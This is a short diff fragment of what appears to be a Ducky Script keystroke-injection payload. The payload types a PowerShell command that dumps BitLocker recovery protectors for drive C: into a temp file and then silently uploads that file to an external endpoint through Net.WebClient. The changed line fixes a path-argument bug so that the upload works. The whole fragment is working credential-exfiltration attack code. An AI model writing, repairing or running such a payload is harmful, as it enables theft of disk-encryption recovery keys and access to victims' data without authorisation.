@@ -14,7 +14,7 @@ STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};manage-bde -status;manage-bde
-STRING  -protectors -get C: 2>$null|Out-File $env:TEMP\bl.txt -Encoding utf8;UD $env:TEMP+'\bl.txt'"
+STRING  -protectors -get C: 2>$null|Out-File $env:TEMP\bl.txt -Encoding utf8;UD ($env:TEMP+'\bl.txt')"
 ENTER
 DELAY 2500
 ALT y
